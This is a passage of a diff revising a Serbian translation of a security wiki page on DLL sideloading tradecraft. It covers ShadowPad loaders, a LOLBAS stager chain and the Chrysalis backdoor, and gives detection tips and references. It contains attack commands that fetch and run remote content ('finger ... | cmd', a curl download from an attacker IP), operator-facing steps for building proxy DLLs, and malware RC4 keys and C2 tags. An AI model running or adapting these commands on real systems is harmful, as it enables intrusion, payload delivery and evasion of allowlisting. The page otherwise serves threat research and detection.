+2. **Zlonamerni DLL učitavač** – smešta se pored EXE datoteke pod očekivanim imenom (`vncutil64loc.dll`, `atiadlxy.dll`, `msedge_proxyLogLOC.dll`). DLL je obično MFC binarna datoteka obfuskirana okvirom ScatterBrain; njegov jedini zadatak je da pronađe šifrovani blob, dešifruje ga i reflektivno mapira ShadowPad.
+3. **Šifrovani blob sa payloadom** – često se čuva kao `<name>.tmp` u istom direktorijumu. Nakon što dešifrovani payload mapira u memoriju, učitavač briše TMP datoteku kako bi uništio forenzičke dokaze.
 
-Napomene o tradecraft-u:
+Napomene o načinu rada:
 
-* Preimenovanje potpisanog EXE-a (uz zadržavanje originalnog `OriginalFileName` u PE zaglavlju) omogućava mu da se predstavlja kao Windows binarna datoteka, a da pritom zadrži potpis proizvođača. Zato oponašajte naviku Ink Dragon-a da postavlja binarne datoteke koje izgledaju kao `conhost.exe`, a zapravo su AMD/NVIDIA alati.
-* Pošto izvršna datoteka ostaje pouzdana, većina kontrola allowlisting-a zahteva samo da vaš zlonamerni DLL bude smešten pored nje. Usredsredite se na prilagođavanje loader DLL-a; potpisani nadređeni fajl obično može da se pokrene bez izmena.
-* ShadowPad-ov decryptor očekuje da se TMP blob nalazi pored loader-a i da može da se menja kako bi obrisao fajl nakon mapiranja. Ostavite direktorijum upisivim dok se payload ne učita; kada se nađe u memoriji, TMP fajl može bezbedno da se obriše radi OPSEC-a.
+* Preimenovanje potpisanog EXE-a (uz zadržavanje originalnog `OriginalFileName` u PE zaglavlju) omogućava mu da se predstavlja kao Windows binarna datoteka, a da pritom zadrži potpis proizvođača; zato oponašajte naviku Ink Dragon-a da postavlja binarne datoteke koje izgledaju kao `conhost.exe`, a zapravo su AMD/NVIDIA uslužni programi.
+* Pošto izvršna datoteka ostaje pouzdana, za zaobilaženje većine kontrola koje dozvoljavaju samo odobrene programe dovoljno je da vaš zlonamerni DLL stoji pored nje. Usredsredite se na prilagođavanje DLL učitavača; potpisani matični program obično može da se pokreće bez izmena.
+* ShadowPad-ov dešifrator očekuje da TMP blob bude pored učitavača i da bude moguće pisati u njega kako bi mogao da isprazni datoteku nakon mapiranja. Ostavite mogućnost pisanja u direktorijum dok se payload ne učita; kada se nađe u memoriji, TMP datoteka može bezbedno da se obriše radi OPSEC-a.
 
-### LOLBAS stager + lanac sideloading-a iz staged arhive (finger → tar/curl → WMI)
+### <span class="translation-source-anchor" id="lolbas-stager--staged-archive-sideloading-chain-finger--tarcurl--wmi"></span>LOLBAS stager + lanac učitavanja iz arhive u fazama (finger → tar/curl → WMI)
 
-Operateri kombinuju DLL sideloading sa LOLBAS-om, tako da je jedini prilagođeni artefakt na disku zlonamerni DLL pored pouzdanog EXE-a:<sup>[[1]](#references)</sup>
+Operateri kombinuju DLL sideloading sa LOLBAS-om tako da je jedini prilagođeni artefakt na disku zlonamerni DLL pored pouzdanog EXE-a:<sup>[[1]](#references)</sup>
 
-- **Učitavač udaljenih komandi (Finger):** skriveni PowerShell pokreće `cmd.exe /c`, preuzima komande sa Finger servera i prosleđuje ih komandi `cmd`:
+- **Učitavač udaljenih komandi (Finger):** Skriveni PowerShell pokreće `cmd.exe /c`, preuzima komande sa Finger servera i prosleđuje ih kroz cevovod u `cmd`:
 
   ```powershell
   powershell.exe Start-Process cmd -ArgumentList '/c finger Galo@91.193.19.108 | cmd' -WindowStyle Hidden
   ```
-  - `finger user@host` preuzima tekst preko TCP/79; `| cmd` izvršava odgovor servera, što operatorima omogućava da rotiraju second stage na strani servera.
+  - `finger user@host` preuzima tekst preko TCP/79; `| cmd` izvršava odgovor servera, omogućavajući operaterima da menjaju drugu fazu na strani servera.
 
-- **Ugrađeno preuzimanje/raspakivanje:** Preuzmite arhivu sa bezazlenom ekstenzijom, raspakujte je i smestite cilj za sideload i DLL u nasumično izabrani folder `%LocalAppData%`:
+- **Ugrađeno preuzimanje/raspakivanje:** Preuzmite arhivu sa bezazlenom ekstenzijom, raspakujte je i pripremite ciljni program za sideloading zajedno sa DLL-om u nasumičnoj fascikli `%LocalAppData%`:
 
   ```powershell
   $base = "$Env:LocalAppData"; $dir = Join-Path $base (Get-Random); curl -s -L -o "$dir.pdf" 79.141.172.212/tcp; mkdir "$dir"; tar -xf "$dir.pdf" -C "$dir"; $exe = "$dir\intelbq.exe"
   ```
-  - `curl -s -L` skriva napredak i prati preusmeravanja; `tar -xf` koristi Windows-ov ugrađeni tar.
+  - `curl -s -L` skriva prikaz napretka i prati preusmerenja; `tar -xf` koristi tar ugrađen u Windows.
 
-- **WMI/CIM pokretanje:** Pokrenite EXE preko WMI-ja, tako da telemetrija prikazuje proces koji je kreirao CIM dok učitava DLL koji se nalazi pored njega:
+- **Pokretanje putem WMI/CIM:** Pokrenite EXE putem WMI-ja tako da telemetrija prikazuje proces koji je kreirao CIM dok učitava DLL koji se nalazi u istom direktorijumu:
 
   ```powershell
   Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine = "`"$exe`""}
   ```
-  - Radi sa binarnim fajlovima koji daju prednost lokalnim DLL-ovima (npr. `intelbq.exe`, `nearby_share.exe`); payload (npr. Remcos) pokreće se pod pouzdanim imenom.
+  - Radi sa binarnim datotekama koje daju prednost lokalnim DLL-ovima (npr. `intelbq.exe`, `nearby_share.exe`); payload (npr. Remcos) izvršava se pod imenom pouzdane datoteke.
 
-- **Lov:** Upozorite na `forfiles` kada se `/p`, `/m` i `/c` pojavljuju zajedno; ta kombinacija je neuobičajena van administratorskih skripti.
+- **Otkrivanje:** Podesite upozorenje za `forfiles` kada se `/p`, `/m` i `/c` pojave zajedno; to je neuobičajeno van administratorskih skripti.
 
 
-## Studija slučaja: NSIS dropper + Bitdefender Submission Wizard sideload (Chrysalis)
+## <span class="translation-source-anchor" id="case-study-nsis-dropper--bitdefender-submission-wizard-sideload-chrysalis"></span>Studija slučaja: NSIS dropper + sideloading kroz Bitdefender Submission Wizard (Chrysalis)
 
-Nedavna intruzija Lotus Blossom zloupotrebila je pouzdan lanac ažuriranja za isporuku droppera upakovanog pomoću NSIS-a, koji je pripremio DLL sideload i payload-ove koji se u potpunosti izvršavaju u memoriji.<sup>[[13]](#references)</sup>
+U nedavnom upadu grupe Lotus Blossom zloupotrebljen je pouzdan lanac ažuriranja za isporuku droppera upakovanog pomoću NSIS-a, koji je pripremio sideloading DLL-a i payload-e koji se u potpunosti izvršavaju u memoriji.<sup>[[13]](#references)</sup>
 
-Tok aktivnosti
-- `update.exe` (NSIS) kreira `%AppData%\Bluetooth`, označava ga kao **HIDDEN**, ubacuje preimenovani Bitdefender Submission Wizard `BluetoothService.exe`, zlonamerni `log.dll` i šifrovani blob `BluetoothService`, a zatim pokreće EXE.
-- Host EXE uvozi `log.dll` i poziva `LogInit`/`LogWrite`. `LogInit` učitava blob pomoću mmap-a; `LogWrite` ga dešifruje prilagođenim tokom zasnovanim na LCG-u (konstante **0x19660D** / **0x3C6EF35F**, ključni materijal izveden iz prethodnog hash-a), prepisuje bafer običnim shellcode-om, oslobađa privremene podatke i prepušta mu izvršavanje.
-- Da bi izbegao IAT, loader razrešava API-je tako što hashira izvozna imena koristeći **FNV-1a basis 0x811C9DC5 + prime 0x1000193**, a zatim primenjuje Murmur-stil avalanche (**0x85EBCA6B**) i poredi rezultat sa hash vrednostima ciljeva sa dodatom salt vrednošću.
+Tok napada
+- `update.exe` (NSIS) pravi `%AppData%\Bluetooth`, označava ga kao **HIDDEN**, smešta preimenovani Bitdefender Submission Wizard `BluetoothService.exe`, zlonamerni `log.dll` i šifrovani blob `BluetoothService`, a zatim pokreće EXE datoteku.
+- EXE datoteka domaćina uvozi `log.dll` i poziva `LogInit`/`LogWrite`. `LogInit` učitava blob mapiranjem u memoriju; `LogWrite` ga dešifruje prilagođenim tokom zasnovanim na LCG-u (konstante **0x19660D** / **0x3C6EF35F**, ključni materijal izveden iz prethodnog heša), prepisuje sadržaj bafera dešifrovanim shellcode-om, oslobađa privremene resurse i prelazi na njegovo izvršavanje.
+- Da bi izbegao IAT, loader pronalazi API-je heširanjem imena izvoza pomoću **FNV-1a osnove 0x811C9DC5 + prostog broja 0x1000193**, zatim primenjuje mešanje nalik Murmuru (**0x85EBCA6B**) i upoređuje rezultat sa ciljnim heševima kojima je dodata so.
 
 Glavni shellcode (Chrysalis)
-- Dešifruje glavni modul nalik PE-u ponavljanjem operacija sabiranja/XOR-a/oduzimanja sa ključem `gQ2JR&9;` kroz pet prolaza, a zatim dinamički učitava `Kernel32.dll` → `GetProcAddress` da bi dovršio razrešavanje importa.
-- Rekonstruiše nizove imena DLL-ova tokom izvršavanja pomoću transformacija rotacije bitova/XOR-a za svaki znak, a zatim učitava `oleaut32`, `advapi32`, `shlwapi`, `user32`, `wininet`, `ole32`, `shell32`.
-- Koristi drugi resolver koji prolazi kroz **PEB → InMemoryOrderModuleList**, parsira svaku izvoznu tabelu u blokovima od 4 bajta uz Murmur-stil mešanja i koristi `GetProcAddress` kao rezervnu opciju samo ako hash nije pronađen.
+- Dešifruje glavni modul nalik PE datoteci ponavljanjem operacija sabiranja/XOR-a/oduzimanja uz ključ `gQ2JR&9;` tokom pet prolaza, a zatim dinamički učitava `Kernel32.dll` → `GetProcAddress` da dovrši razrešavanje uvoza.
+- Tokom izvršavanja rekonstruiše stringove sa imenima DLL-ova transformacijama rotacije bitova/XOR-a za svaki znak, a zatim učitava `oleaut32`, `advapi32`, `shlwapi`, `user32`, `wininet`, `ole32`, `shell32`.
+- Koristi drugi mehanizam za pronalaženje funkcija koji prolazi kroz **PEB → InMemoryOrderModuleList**, obrađuje svaku tabelu izvoza u blokovima od 4 bajta uz mešanje nalik Murmuru i pribegava funkciji `GetProcAddress` samo ako ne pronađe heš.
 
 Ugrađena konfiguracija i C2
-- Konfiguracija se nalazi u odbačenoj datoteci `BluetoothService` na **offset-u 0x30808** (veličina **0x980**) i dešifruje se pomoću RC4 ključa `qwhvb^435h&*7`, čime se otkrivaju C2 URL i User-Agent.
-- Beacon-i formiraju host profil razdvojen tačkama, dodaju prefiks `4Q`, a zatim ga šifruju pomoću RC4 ključa `vAuig34%^325hGV` pre slanja preko HTTPS-a pomoću `HttpSendRequestA`. Odgovori se dešifruju pomoću RC4-a i obrađuju na osnovu taga (`4T` shell, `4V` izvršavanje procesa, `4W/4X` upisivanje datoteke, `4Y` čitanje/eksfiltracija, `4\\` deinstalacija, `4` enumeracija diskova/datoteka + slučajevi prenosa u delovima).
-- Režim izvršavanja zavisi od CLI argumenata: bez argumenata = instalira postojanost (service/Run ključ) koji upućuje na `-i`; `-i` ponovo pokreće sam sebe sa `-k`; `-k` preskače instalaciju i pokreće payload.
+- Konfiguracija se nalazi unutar smeštene datoteke `BluetoothService` na **ofsetu 0x30808** (veličina **0x980**) i dešifruje se algoritmom RC4 pomoću ključa `qwhvb^435h&*7`, čime se otkrivaju C2 URL i User-Agent.
+- Beacon poruke formiraju profil računara sa poljima razdvojenim tačkama, dodaju oznaku `4Q` na početak, a zatim šifruju sadržaj algoritmom RC4 pomoću ključa `vAuig34%^325hGV` pre `HttpSendRequestA` preko HTTPS-a. Odgovori se dešifruju algoritmom RC4 i usmeravaju prema oznaci (`4T` shell, `4V` izvršavanje procesa, `4W/4X` upis datoteke, `4Y` čitanje/eksfiltracija, `4\\` deinstalacija, `4` popis diskova/datoteka + slučajevi prenosa u segmentima).
+- Režim izvršavanja određuju CLI argumenti: bez argumenata = uspostavljanje perzistencije (servis/Run ključ) koja upućuje na `-i`; `-i` ponovo pokreće sopstvenu datoteku sa `-k`; `-k` preskače instalaciju i pokreće payload.
 
 Uočeni alternativni loader
-- U istoj intruziji ubačen je Tiny C Compiler, a pokrenut je `svchost.exe -nostdlib -run conf.c` iz `C:\ProgramData\USOShared\`, uz `libtcc.dll` u istom direktorijumu. C izvorni kod koji je dostavio napadač sadržao je shellcode, koji je kompajliran i pokrenut u memoriji bez zapisivanja PE-a na disk. Ponovite postupak pomoću:
+- U istom upadu smešten je i Tiny C Compiler i izvršen `svchost.exe -nostdlib -run conf.c` iz `C:\ProgramData\USOShared\`, uz `libtcc.dll` pored njega. C izvorni kod koji je dostavio napadač sadržao je ugrađeni shellcode, koji je kompajliran i pokrenut u memoriji bez upisivanja PE datoteke na disk. Postupak se može ponoviti pomoću:
 
 ```cmd
 C:\ProgramData\USOShared\tcc.exe -nostdlib -run conf.c
 ```
 
-- Ova faza kompajliranja i pokretanja zasnovana na TCC-u uvezla je `Wininet.dll` tokom izvršavanja i preuzela shellcode druge faze sa hardkodiranog URL-a, čime je obezbedila fleksibilan loader koji se predstavlja kao pokretanje kompajlera.
+- Ova faza kompajliranja i pokretanja zasnovana na TCC-u uvozila je `Wininet.dll` tokom izvršavanja i preuzimala shellcode druge faze sa URL-a ugrađenog u kod, pružajući fleksibilan loader koji se predstavlja kao pokretanje kompajlera.
 
-## Sideloading potpisanog hosta uz proxyovanje exporta + parkiranje niti hosta
+## <span class="translation-source-anchor" id="signed-host-sideloading-with-export-proxying--host-thread-parking"></span>Učitavanje DLL-a uz potpisani host pomoću prosleđivanja izvezenih funkcija + zadržavanje glavne niti hosta
 
-Neki lanci DLL sideloadinga dodaju **inženjering stabilnosti** kako bi legitimni host ostao aktivan dovoljno dugo da kasnije faze budu ispravno učitane, umesto da se sruši nakon učitavanja zlonamernog DLL-a.<sup>[[11]](#references)</sup>
+Neki lanci učitavanja DLL-a uz aplikaciju dodaju **mere za stabilnost** kako bi legitimni host ostao aktivan dovoljno dugo da se kasnije faze pravilno učitaju, umesto da se sruši nakon učitavanja zlonamernog DLL-a.<sup>[[11]](#references)</sup>
 
 Uočeni obrazac
-- Postavite pouzdani EXE pored zlonamernog DLL-a, koristeći očekivani naziv zavisnosti kao što je `version.dll`.
-- Zlonamerni DLL **proxyuje svaki očekivani export** ka pravom sistemskom DLL-u (na primer `%SystemRoot%\\System32\\version.dll`), tako da razrešavanje uvoza i dalje uspeva, a host proces nastavlja da radi.
-- Nakon učitavanja, zlonamerni DLL **patchuje ulaznu tačku hosta** tako da glavna nit upadne u beskonačnu `Sleep` petlju, umesto da se završi ili pokrene putanje koda koje bi okončale proces.
-- Nova nit obavlja stvarni zlonamerni posao: dešifruje naziv ili putanju DLL-a naredne faze (RC4/XOR su uobičajeni), a zatim ga pokreće pomoću `LoadLibrary`.
+- Postaviti pouzdani EXE pored zlonamernog DLL-a, koristeći očekivano ime zavisnosti, kao što je `version.dll`.
+- Zlonamerni DLL **prosleđuje svaku očekivanu izvezenu funkciju** stvarnom sistemskom DLL-u (na primer `%SystemRoot%\\System32\\version.dll`), tako da razrešavanje uvoza i dalje uspeva, a proces hosta nastavlja da radi.
+- Nakon učitavanja, zlonamerni DLL **menja ulaznu tačku hosta** tako da glavna nit ulazi u beskonačnu petlju `Sleep`, umesto da se završi ili izvršava putanje koda koje bi okončale proces.
+- Nova nit obavlja stvarni zlonamerni posao: dešifruje ime ili putanju DLL-a sledeće faze (RC4/XOR su česti), a zatim ga pokreće pomoću `LoadLibrary`.
 
 Zašto je ovo važno
-- Uobičajeno proxyovanje DLL-a čuva kompatibilnost API-ja, ali ne garantuje da će host ostati aktivan dovoljno dugo za kasnije faze.
-- Parkiranje glavne niti u `Sleep(INFINITE)` jednostavan je način da potpisani proces ostane aktivan dok loader obavlja dešifrovanje, pripremu ili pokretanje mrežne komunikacije u radnoj niti.
-- Traženje samo sumnjivog `DllMain`-a može da propusti ovaj obrazac ako se zanimljivo ponašanje odvija nakon patchovanja ulazne tačke hosta i pokretanja sekundarne niti.
+- Uobičajeno prosleđivanje funkcija DLL-a čuva kompatibilnost API-ja, ali ne garantuje da će host ostati aktivan dovoljno dugo za kasnije faze.
+- Zadržavanje glavne niti u `Sleep(INFINITE)` jednostavan je način da potpisani proces ostane aktivan dok loader u radnoj niti obavlja dešifrovanje, pripremu naredne faze ili početno uspostavljanje mrežne veze.
+- Potraga samo za sumnjivim `DllMain` može da propusti ovaj obrazac ako se relevantno ponašanje javlja nakon izmene ulazne tačke hosta i pokretanja sekundarne niti.
 
-Minimalni tok rada
-1. Kopirajte potpisani host EXE i utvrdite koji DLL učitava iz lokalnog direktorijuma.
-2. Napravite proxy DLL koji eksportuje iste funkcije i prosleđuje ih legitimnom DLL-u.
-3. U `DllMain(DLL_PROCESS_ATTACH)` kreirajte radnu nit.
-4. Iz te niti patchujte ulaznu tačku hosta ili rutinu pokretanja glavne niti tako da se vrti u petlji koja poziva `Sleep`.
-5. Dešifrujte naziv/konfiguraciju DLL-a naredne faze i pozovite `LoadLibrary` ili ručno mapirajte payload.
+Minimalni postupak
+1. Kopirati potpisani EXE hosta i utvrditi koji DLL učitava iz lokalnog direktorijuma.
+2. Napraviti proxy DLL koji izvozi iste funkcije i prosleđuje ih legitimnom DLL-u.
+3. U `DllMain(DLL_PROCESS_ATTACH)` kreirati radnu nit.
+4. Iz te niti izmeniti ulaznu tačku hosta ili početnu rutinu glavne niti tako da se izvršava u petlji na `Sleep`.
+5. Dešifrovati ime/konfiguraciju DLL-a sledeće faze i pozvati `LoadLibrary` ili ručno mapirati payload.
 
-Odbrambene tačke za proveru
-- Potpisani procesi koji učitavaju `version.dll` ili slične uobičajene biblioteke iz sopstvenog direktorijuma aplikacije umesto iz `System32`.
-- Memorijske izmene na ulaznoj tački procesa ubrzo nakon učitavanja slike, naročito skokovi/pozivi preusmereni na `Sleep`/`SleepEx`.
-- Niti koje kreira proxy DLL, a koje odmah pozivaju `LoadLibrary` za drugi DLL sa dešifrovanim nazivom.
-- Proxy DLL-ovi sa svim exportima, smešteni pored izvršnih datoteka dobavljača u direktorijumima za pripremu koji omogućavaju upis, kao što su `ProgramData`, `%TEMP%` ili putanje do raspakovanih arhiva.
+Smernice za odbrambenu analizu
+- Potpisani procesi koji učitavaju `version.dll` ili slične često korišćene biblioteke iz sopstvenog direktorijuma aplikacije umesto iz `System32`.
+- Izmene memorije na ulaznoj tački procesa ubrzo nakon učitavanja slike, naročito skokovi/pozivi preusmereni na `Sleep`/`SleepEx`.
+- Niti koje kreira proxy DLL, a koje odmah pozivaju `LoadLibrary` za drugi DLL čije je ime dešifrovano.
+- Proxy DLL-ovi koji izvoze sve funkcije, postavljeni pored izvršnih datoteka dobavljača u upisivim direktorijumima za pripremu, kao što su `ProgramData`, `%TEMP%` ili putanje raspakovanih arhiva.
 
-## <span class="translation-source-anchor" id="references"></span>Литература
+## <span class="translation-source-anchor" id="references"></span>Literatura
 
-- [1] [Red Canary – Obaveštajni uvidi: januar 2026](https://redcanary.com/blog/threat-intelligence/intelligence-insights-january-2026/)
-- [2] [CVE-2025-1729 - Podizanje privilegija pomoću TPQMAssistant.exe](https://trustedsec.com/blog/cve-2025-1729-privilege-escalation-using-tpqmassistant-exe)
+- [1] [Red Canary – Obaveštajni uvidi: januar 2026.](https://redcanary.com/blog/threat-intelligence/intelligence-insights-january-2026/)
+- [2] [CVE-2025-1729 - Eskalacija privilegija pomoću TPQMAssistant.exe](https://trustedsec.com/blog/cve-2025-1729-privilege-escalation-using-tpqmassistant-exe)
 - [3] [Microsoft Store - TPQM Assistant UWP](https://apps.microsoft.com/detail/9mz08jf4t3ng)
 - [4] [Pranay Bafna – TCAPT: DLL hijacking](https://medium.com/@pranaybafna/tcapt-dll-hijacking-888d181ede8e)
-- [5] [cocomelonc – DLL hijacking u Windows-u. Jednostavan primer u C-u.](https://cocomelonc.github.io/pentest/2021/09/24/dll-hijacking-1.html)
-- [6] [Check Point Research – Nimbus Manticore postavlja novi malware usmeren na Evropu](https://research.checkpoint.com/2025/nimbus-manticore-deploys-new-malware-targeting-europe/)
-- [7] [TrustedSec – Hakovanje pristupačnosti: kada se DLL hijackovi susretnu sa Windows pomoćnim alatima](https://trustedsec.com/blog/hack-cessibility-when-dll-hijacks-meet-windows-helpers)
+- [5] [cocomelonc – DLL hijacking u Windowsu. Jednostavan primer u C-u.](https://cocomelonc.github.io/pentest/2021/09/24/dll-hijacking-1.html)
+- [6] [Check Point Research – Nimbus Manticore postavlja novi malver usmeren na Evropu](https://research.checkpoint.com/2025/nimbus-manticore-deploys-new-malware-targeting-europe/)
+- [7] [TrustedSec – Hack-cessibility: Kada se DLL hijacking susretne sa Windows pomoćnim alatima](https://trustedsec.com/blog/hack-cessibility-when-dll-hijacks-meet-windows-helpers)
 - [8] [PoC – api0cradle/Narrator-dll](https://github.com/api0cradle/Narrator-dll)
 - [9] [Sysinternals Process Monitor](https://learn.microsoft.com/sysinternals/downloads/procmon)
-- [10] [Unit 42 – Digitalni dvojnici: anatomija evoluirajućih kampanja lažnog predstavljanja koje distribuiraju Gh0st RAT](https://unit42.paloaltonetworks.com/impersonation-campaigns-deliver-gh0st-rat/)
-- [11] [Unit 42 – Podudarni interesi: analiza klastera pretnji usmerenih na vladu jedne države jugoistočne Azije](https://unit42.paloaltonetworks.com/espionage-campaigns-target-se-asian-government-org/)
-- [12] [Check Point Research – Unutar Ink Dragon-a: otkrivanje relay mreže i unutrašnjeg funkcionisanja prikrivene ofanzivne operacije](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
-- [13] [Rapid7 – Backdoor Chrysalis: detaljna analiza Lotus Blossom-ovog kompleta alata](https://www.rapid7.com/blog/post/tr-chrysalis-backdoor-dive-into-lotus-blossoms-toolkit)
-- [14] [0xdf – HTB Bruno ZipSlip → DLL hijack lanac](https://0xdf.gitlab.io/2026/02/24/htb-bruno.html)
-- [15] [Unit 42 – Praćenje špijunskih kampanja iranske APT grupe Screening Serpens iz 2026. godine](https://unit42.paloaltonetworks.com/tracking-iran-apt-screening-serpens/)
-- [16] [Microsoft Learn – Element `<appDomainManagerAssembly>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/appdomainmanagerassembly-element)
-- [17] [Microsoft Learn – Element `<appDomainManagerType>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/appdomainmanagertype-element)
-- [18] [Microsoft Learn – Element `<probing>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/probing-element)
-- [19] [Microsoft Learn – Element `<bypassTrustedAppStrongNames>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/bypasstrustedappstrongnames-element)
-- [20] [Microsoft Learn – Element `<publisherPolicy>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/publisherpolicy-element)
-- [21] [Microsoft Learn – Element `<requiredRuntime>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/startup/requiredruntime-element)
-- [22] [Check Point Research – Brzi i žestoki: operacije Nimbus Manticore tokom iranskog sukoba](https://research.checkpoint.com/2026/fast-and-furious-nimbus-manticore-operations-during-the-iranian-conflict/)
-- [23] [Microsoft Learn – Radnje zadataka](https://learn.microsoft.com/en-us/windows/win32/taskschd/task-actions)
+- [10] [Unit 42 – Digitalni dvojnici: anatomija promenljivih kampanja lažnog predstavljanja koje distribuiraju Gh0st RAT](https://unit42.paloaltonetworks.com/impersonation-campaigns-deliver-gh0st-rat/)
+- [11] [Unit 42 – Interesi koji se prepliću: analiza grupa pretnji usmerenih na vladu jedne zemlje jugoistočne Azije](https://unit42.paloaltonetworks.com/espionage-campaigns-target-se-asian-government-org/)
+- [12] [Check Point Research – Unutar Ink Dragon-a: otkrivanje mreže za prosleđivanje i unutrašnjeg funkcionisanja prikrivene napadačke operacije](https://research.checkpoint.com/2025/ink-dragons-relay-network-and-offensive-operation/)
+- [13] [Rapid7 – Chrysalis backdoor: detaljna analiza Lotus Blossom skupa alata](https://www.rapid7.com/blog/post/tr-chrysalis-backdoor-dive-into-lotus-blossoms-toolkit)
+- [14] [0xdf – HTB Bruno ZipSlip → lanac DLL hijacking-a](https://0xdf.gitlab.io/2026/02/24/htb-bruno.html)
+- [15] [Unit 42 – Praćenje špijunskih kampanja iranske APT grupe Screening Serpens iz 2026.](https://unit42.paloaltonetworks.com/tracking-iran-apt-screening-serpens/)
+- [16] [Microsoft Learn – element `<appDomainManagerAssembly>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/appdomainmanagerassembly-element)
+- [17] [Microsoft Learn – element `<appDomainManagerType>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/appdomainmanagertype-element)
+- [18] [Microsoft Learn – element `<probing>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/probing-element)
+- [19] [Microsoft Learn – element `<bypassTrustedAppStrongNames>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/bypasstrustedappstrongnames-element)
+- [20] [Microsoft Learn – element `<publisherPolicy>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/runtime/publisherpolicy-element)
+- [21] [Microsoft Learn – element `<requiredRuntime>`](https://learn.microsoft.com/en-us/dotnet/framework/configure-apps/file-schema/startup/requiredruntime-element)
+- [22] [Check Point Research – Brzo i žestoko: operacije Nimbus Manticore tokom iranskog sukoba](https://research.checkpoint.com/2026/fast-and-furious-nimbus-manticore-operations-during-the-iranian-conflict/)
+- [23] [Microsoft Learn – Radnje zadatka](https://learn.microsoft.com/en-us/windows/win32/taskschd/task-actions)
 - [24] [MITRE ATT&CK – T1574.014 AppDomainManager](https://attack.mitre.org/techniques/T1574/014/)
 - [25] [Unit 42 – CL-STA-1062 cilja vlade i kritičnu infrastrukturu jugoistočne Azije](https://unit42.paloaltonetworks.com/cl-sta-1062-tinyrct-backdoor/)
-- [26] [Elastic Security Labs – Rekonstrukcija i otkrivanje hijackinga DLL-ova prema redosledu pretrage u Windows-u pomoću Elastic Defend 9.5.0](https://www.elastic.co/security-labs/threat-command/dll-search-order-hijacking-elastic-defend)
-- [27] [Microsoft Learn – Pravljenje izvornih biblioteka pomoću Native AOT-a](https://learn.microsoft.com/en-us/dotnet/core/deploying/native-aot/libraries)
-- [28] [Microsoft Learn – Izvorni exporti pomoću Native AOT-a](https://learn.microsoft.com/en-us/dotnet/core/deploying/native-aot/interop#native-exports)
+- [26] [Elastic Security Labs – Rekonstrukcija i otkrivanje DLL hijacking-a redosleda pretrage u Windowsu pomoću Elastic Defend 9.5.0](https://www.elastic.co/security-labs/threat-command/dll-search-order-hijacking-elastic-defend)
+- [27] [Microsoft Learn – Izrada nativnih biblioteka pomoću Native AOT-a](https://learn.microsoft.com/en-us/dotnet/core/deploying/native-aot/libraries)
+- [28] [Microsoft Learn – Nativne izvezene funkcije uz Native AOT](https://learn.microsoft.com/en-us/dotnet/core/deploying/native-aot/interop#native-exports)
 - [29] [Microsoft Learn – ModuleInitializerAttribute](https://learn.microsoft.com/en-us/dotnet/api/system.runtime.compilerservices.moduleinitializerattribute?view=net-7.0)
-- [30] [Microsoft Learn – Redosled pretrage biblioteka za dinamičko povezivanje](https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order)
+- [30] [Microsoft Learn – Redosled pretrage biblioteka sa dinamičkim povezivanjem](https://learn.microsoft.com/en-us/windows/win32/dlls/dynamic-link-library-search-order)
 - [31] [Microsoft Learn – PE format](https://learn.microsoft.com/en-us/windows/win32/debug/pe-format)
 - [32] [FortiGuard Labs – Otkrivanje varijante SectopRAT-a ugrađene u legitiman softver](https://www.fortinet.com/blog/threat-research/uncovering-a-sectoprat-variant-embedded-in-legitimate-software)
 - [33] [Mandiant – Krađa LIGHTSHOW-a (prvi deo)](https://cloud.google.com/blog/topics/threat-intelligence/lightshow-north-korea-unc2970/)
 - [34] [Kaspersky Securelist – Operacija FlashHole](https://securelist.com/lazarus-operation-flashhole/121541/)
-- [35] [Kaspersky Securelist – NetamLoader, .NET framework za učitavanje zasnovan na XAML-u](https://securelist.com/netamloader/121676)
-
-{{#include ../../../banners/hacktricks-training.md}}
+- [35] [Kaspersky Securelist – NetamLoader: .NET okvir za učitavanje zasnovan na XAML-u](https://securelist.com/netamloader/121676)
+- [36] [ESET Research – SlippyNunchucks zloupotrebljava mehanizam promocije brenda Sogou Input Method-a](https://welivesecurity.com/en/eset-research/slippynunchucks-hijacks-sogou-input-methods-brand-promotion-mechanism-to-distribute-malware)
